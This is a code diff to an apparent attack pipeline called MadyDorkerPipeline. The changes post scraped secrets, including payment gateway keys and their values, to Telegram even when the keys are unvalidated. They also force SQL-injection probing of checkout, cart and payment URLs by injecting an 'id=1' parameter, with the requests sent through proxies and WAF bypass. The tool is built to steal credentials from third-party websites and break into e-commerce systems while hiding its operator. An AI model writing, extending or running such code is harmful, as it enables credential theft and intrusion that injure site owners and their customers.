@@ -2987,6 +2987,26 @@ class MadyDorkerPipeline:
                                     logger.debug(f"Suppressed secret type '{secret.type}' from {url[:50]}")
                                     continue
 
+                                # v10g: ML pre-send gate — filter before Telegram post
+                                if self.ml_filter:
+                                    try:
+                                        _ml_secret_match = {
+                                            "url": url,
+                                            "type": secret.type,
+                                            "value": secret.value,
+                                            "confidence": getattr(secret, "confidence", 0.8),
+                                            "key_name": getattr(secret, "key_name", ""),
+                                            "category": secret.category,
+                                        }
+                                        _ml_fr = self.ml_filter.filter_secret(secret_match=_ml_secret_match)
+                                        if not _ml_fr.is_positive:
+                                            logger.debug(
+                                                f"[ML-PreSend] Filtered {secret.type} from {url[:50]}"
+                                            )
+                                            continue
+                                    except Exception as _ml_e:
+                                        logger.debug(f"[ML-PreSend] Error (keeping secret): {_ml_e}")
+
                                 if secret.category == "gateway":
                                     # ── Pre-validate gateway keys before reporting ──
                                     # If key_validator has a checker for this type,
@@ -3033,11 +3053,27 @@ class MadyDorkerPipeline:
                                     if is_validated_live is True:
                                         pass  # Already reported by validate_and_report
                                     elif is_validated_live is None:
-                                        # No validator or validation failed — hold back, don't post
-                                        logger.info(
-                                            f"⏭️ Unvalidated gateway held back from Telegram: "
-                                            f"{secret.type} ({secret.confidence:.0%}) from {url[:50]}"
-                                        )
+                                        # v10g: High-confidence unvalidated keys → post with warning
+                                        if getattr(secret, "confidence", 0.0) > 0.75 and self.reporter:
+                                            try:
+                                                await self.reporter.report_secret(
+                                                    url,
+                                                    f"⚠️ Unvalidated {secret.type}",
+                                                    getattr(secret, "key_name", secret.type),
+                                                    secret.value,
+                                                    secret.category,
+                                                )
+                                                logger.info(
+                                                    f"⚠️ Unvalidated gateway posted (conf={secret.confidence:.0%}): "
+                                                    f"{secret.type} from {url[:50]}"
+                                                )
+                                            except Exception as _rep_e:
+                                                logger.debug(f"Unvalidated gateway report failed: {_rep_e}")
+                                        else:
+                                            logger.info(
+                                                f"⏭️ Unvalidated gateway held back from Telegram: "
+                                                f"{secret.type} ({getattr(secret, 'confidence', 0):.0%}) from {url[:50]}"
+                                            )
                                     # is_validated_live is False → dead key, skip Telegram
 
                                     # v9.1: Only feed VALIDATED LIVE gateways to Mady (no false positives)
@@ -3104,11 +3140,27 @@ class MadyDorkerPipeline:
                                     if is_validated_live is True:
                                         pass  # Already reported by validate_and_report
                                     elif is_validated_live is None:
-                                        # Unvalidated — hold back from Telegram
-                                        logger.info(
-                                            f"⏭️ Unvalidated secret held back: "
-                                            f"{secret.type} ({secret.confidence:.0%}) from {url[:50]}"
-                                        )
+                                        # v10g: High-confidence unvalidated secrets → post with warning
+                                        if getattr(secret, "confidence", 0.0) > 0.75 and self.reporter:
+                                            try:
+                                                await self.reporter.report_secret(
+                                                    url,
+                                                    f"⚠️ Unvalidated {secret.type}",
+                                                    getattr(secret, "key_name", secret.type),
+                                                    secret.value,
+                                                    secret.category,
+                                                )
+                                                logger.info(
+                                                    f"⚠️ Unvalidated secret posted (conf={secret.confidence:.0%}): "
+                                                    f"{secret.type} from {url[:50]}"
+                                                )
+                                            except Exception as _rep_e:
+                                                logger.debug(f"Unvalidated secret report failed: {_rep_e}")
+                                        else:
+                                            logger.info(
+                                                f"⏭️ Unvalidated secret held back: "
+                                                f"{secret.type} ({getattr(secret, 'confidence', 0):.0%}) from {url[:50]}"
+                                            )
                                     # is_validated_live is False → dead, skip Telegram
 
                                     # v9.1: Only feed VALIDATED LIVE secrets to Mady (no false positives)
@@ -3638,14 +3690,29 @@ class MadyDorkerPipeline:
 
                     # Step 4: SQLi Testing (now with cookie/header/POST injection + WAF bypass)
                     # Also test param URLs discovered by the recursive crawler
-                    # v10f: Skip paramless URLs — 89% of SQLi failures were on URLs with no query params
-                    if self.config.sqli_enabled and _has_query_params:
+                    # v10g: Paramless payment/port URLs get probe param injected (was silently skipped)
+                    _sqli_test_url = url
+                    if self.config.sqli_enabled and not _has_query_params:
+                        _payment_path_kw = (
+                            "checkout", "cart", "payment", "pay", "order",
+                            "product", "purchase", "billing", "shop", "buy",
+                        )
+                        _up_lower = _url_parsed.path.lower()
+                        if (
+                            any(kw in _up_lower for kw in _payment_path_kw)
+                            or result.get("source") in (
+                                "payment_checkout", "port_scan", "payment_discovery"
+                            )
+                            or bool(result.get("alt_http_ports"))
+                        ):
+                            _sqli_test_url = url + ("&" if "?" in url else "?") + "id=1"
+                    if self.config.sqli_enabled and (_has_query_params or _sqli_test_url != url):
                         try:
                             # Set proxy for SQLi requests (avoids exposing server IP)
                             self.sqli_scanner.proxy = _url_proxy
                             sqli_results = await asyncio.wait_for(
                                 self.sqli_scanner.scan(
-                                    url,
+                                    _sqli_test_url,
                                     session,
                                     waf_name=waf_name,
                                     protection_info=waf_info,
